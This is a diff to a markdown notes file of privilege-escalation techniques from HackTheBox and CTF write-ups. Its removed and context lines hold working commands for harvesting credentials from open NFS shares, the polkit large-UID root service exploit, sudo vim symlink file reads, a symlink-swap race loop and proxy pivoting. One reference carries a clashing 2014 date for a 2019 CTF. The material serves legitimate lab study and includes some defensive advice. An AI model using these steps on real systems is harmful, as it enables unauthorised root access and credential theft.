@@ -12,15 +12,12 @@ Techniques from HackTheBox machine writeups covering sudo abuse, service misconf
 - [PostgreSQL COPY TO PROGRAM RCE (Slonik HTB)](#postgresql-copy-to-program-rce-slonik-htb)
 - [PostgreSQL Backup Credential Extraction (Slonik HTB)](#postgresql-backup-credential-extraction-slonik-htb)
 - [SSH Unix Socket Tunneling (Slonik HTB)](#ssh-unix-socket-tunneling-slonik-htb)
-- [NFS Share Exploitation for Sensitive Data (Slonik HTB)](#nfs-share-exploitation-for-sensitive-data-slonik-htb)
 - [PaperCut Print Deploy Privilege Escalation (Bamboo HTB)](#papercut-print-deploy-privilege-escalation-bamboo-htb)
-- [Squid Proxy Pivoting to Internal Services (Bamboo HTB)](#squid-proxy-pivoting-to-internal-services-bamboo-htb)
 - [Zabbix Admin Password Reset via MySQL (Watcher HTB)](#zabbix-admin-password-reset-via-mysql-watcher-htb)
 - [WinSSHTerm Encrypted Credential Decryption (Atlas HTB)](#winsshterm-encrypted-credential-decryption-atlas-htb)
 - [sudo file -m Magic File Directory Traversal (OTW Advent 2018)](#sudo-file--m-magic-file-directory-traversal-otw-advent-2018)
 - [CVE-2018-19788 — polkit UID Integer Overflow → Systemd RCE (OTW Advent 2018)](#cve-2018-19788--polkit-uid-integer-overflow--systemd-rce-otw-advent-2018)
 - [Sudo Glob Path + Symlink Confused Deputy via vim (STEM CTF 2019)](#sudo-glob-path--symlink-confused-deputy-via-vim-stem-ctf-2019)
-- [TOCTOU Symlink Swap Race on FileChecker (STEM CTF 2019)](#toctou-symlink-swap-race-on-filechecker-stem-ctf-2019)
 
 ---
 
@@ -174,22 +171,6 @@ PGPASSWORD='postgres' psql -h localhost -p 25432 -U postgres
 
 ---
 
-## NFS Share Exploitation for Sensitive Data (Slonik HTB)
-
-Enumerate and mount NFS (Network File System) shares to find database backups, SSH keys, and config files with credentials:
-```bash
-showmount -e TARGET
-# /var/backups (everyone)
-# /home        (everyone)
-mount -t nfs TARGET:/var/backups /mnt/backups
-mount -t nfs TARGET:/home /mnt/home
-# Check for: database backups, SSH keys, config files with credentials
-```
-
-**Key insight:** NFS shares exported with `(everyone)` access require no authentication. Always check `showmount -e` early in enumeration -- exposed `/home` directories often contain SSH keys, and `/var/backups` frequently holds database dumps with credentials.
-
----
-
 ## PaperCut Print Deploy Privilege Escalation (Bamboo HTB)
 
 Root-owned systemd service (`pc-print-deploy`) runs binaries from a user-owned directory (`/home/papercut/`). The `server-command` shell script, owned by the `papercut` user, executes as root during certain admin operations. Modify this user-owned script to inject a payload, then trigger execution via admin API.
@@ -207,21 +188,6 @@ bash -p
 ```
 
 **Key insight:** When a root-owned service runs binaries or scripts from a user-writable directory, check `ls -la` on every file in the execution path. The systemd service file (`/etc/systemd/system/`) defines `ExecStart` but may lack `User=` directive, running everything as root.
-
----
-
-## Squid Proxy Pivoting to Internal Services (Bamboo HTB)
-
-Route traffic through a Squid proxy to reach internal services not directly accessible:
-```bash
-# Enumerate internal services through Squid proxy
-curl -x http://TARGET:3128 http://127.0.0.1:9191/app
-curl -x http://TARGET:3128 http://127.0.0.1:8080/
-# Set proxy for all tools:
-export http_proxy=http://TARGET:3128
-```
-
-**Key insight:** Squid proxies on port 3128 are a pivot point to internal services bound to 127.0.0.1. Set `http_proxy` globally and access internal admin panels, databases, and APIs that are invisible from external scans.
 
 ---
 
@@ -263,71 +229,10 @@ sudo -u santa file -m /root/ .
 
 Chain with `file -m /path/to/file -i -r .` to read file contents into the error channel when the file command tries to compile entries as magic.
 
-**Key insight:** Sudoers audits usually focus on the main binary, not its secondary flags. `file -m`, `tar --to-command`, `find -exec`, and `awk -f` all turn an innocuous sudo rule into directory listing or command execution. Enumerate sudo rules with `sudo -l` and then look up GTFOBins for each entry.
-
-**References:** OverTheWire Advent 2018 — Lostpresent, writeup 12785
-
----
-
 ## CVE-2018-19788 — polkit UID Integer Overflow → Systemd RCE (OTW Advent 2018)
 
 **Pattern:** polkit treated UIDs greater than `INT_MAX` (`2147483647`) as "unknown user" and *skipped* authentication. Create a user with `UID = 4020181224`, then run `systemctl enable --now /path/to/pwn.service` — polkit lets the call through without prompting, and systemd runs the service as root.
 
-```bash
-useradd -u 4020181224 -m loluser
-su loluser
-# ~/pwn.service:
-# [Service]
-# ExecStart=/bin/bash -c 'cat /root/flag > /tmp/out'
-systemctl enable --now /home/loluser/pwn.service
-cat /tmp/out
-```
-
-**Key insight:** Any integer-based permission check that compares with signed integers breaks for UID > INT_MAX. The patched version of polkit treats invalid UIDs as `root`'s opposite — *always deny*. Remembering the numeric constant 4020181224 lets you spot vulnerable boxes immediately.
-
-**References:** OverTheWire Advent Bonanza 2018 — writeup 12764
-
----
-
 ## Sudo Glob Path + Symlink Confused Deputy via vim (STEM CTF 2019)
 
 **Pattern:** `/etc/sudoers` grants vim on a glob path — `ctf ALL=(root) NOPASSWD: /usr/bin/vim /home/ctf/*/*/HackMe2.txt`. The glob constrains the *pathname*, not the *file it refers to*. Create any matching path as a symlink to `/root/flag.txt` and vim will happily dereference it and open the real target with root privileges.
-
-```bash
-# Set up directory tree that matches /home/ctf/*/*/HackMe2.txt
-mkdir -p ~/a/b
-ln -s /root/flag.txt ~/a/b/HackMe2.txt
-
-# sudo resolves the pathname string, but open() follows the symlink
-sudo /usr/bin/vim /home/ctf/a/b/HackMe2.txt
-# :!cat % inside vim prints /root/flag.txt contents
-```
-
-**Key insight:** Sudoers path matching happens on the literal argv string, but the binary itself dereferences symlinks. Any "edit only this file" sudo rule that uses a wildcard is exploitable this way — not just vim (also `less`, `cat`, `head`, `tail`, `cp`, `chmod`, `truncate`, any tool that open()s the path). Defense requires `secure_path`, absolute paths without globs, and ideally a file-reading helper that calls `realpath()` and checks against an allow-list.
-
-**References:** STEM CTF: Cyber Challenge 2019 — January 8 2014, writeup 13301
-
----
-
-## TOCTOU Symlink Swap Race on FileChecker (STEM CTF 2019)
-
-**Pattern:** A setuid binary checks a path's ownership/permissions with `stat()` and only then `open()`s it (or vice versa) — the classic Time-Of-Check / Time-Of-Use window. Run two tight loops in parallel: one rapidly alternates a symlink between a dummy file (that passes the check) and `/root/flag.txt` (that the attacker cannot read), the other invokes the checker and greps for the flag marker. Eventually the two line up and the checker reads the flag while it passed validation on the dummy.
-
-```bash
-# redirect.sh — swap the symlink forever
-while true; do
-    ln -sf dummy.txt link
-    ln -sf /root/flag.txt link
-done &
-
-# runfile.sh — hammer the vulnerable binary; print when it leaks MCA{
-while true; do
-    ./FileChecker link 2>/dev/null | grep -m1 'MCA{' && break
-done
-```
-
-Run them concurrently in the same shell (`./redirect.sh &` then `./runfile.sh`) and wait — usually a few seconds to a minute. Tighten the race with `renameat2(RENAME_EXCHANGE)` or a userfaultfd/inotify-synced swap if the loop is too slow.
-
-**Key insight:** Any two-syscall access pattern on a path (e.g. `stat()` then `open()`, `access()` then `fopen()`) is racey. `access(2)` in particular is explicitly documented as unsafe for security decisions. Defense uses `openat()` + `fstat()` on the returned fd, or `O_NOFOLLOW` to reject symlinks entirely. As an attacker, flip the symlink at ~1M ops/sec with a bash loop or a C program using `renameat2`.
-
-**References:** STEM CTF: Cyber Challenge 2019 — Race You, writeup 13376
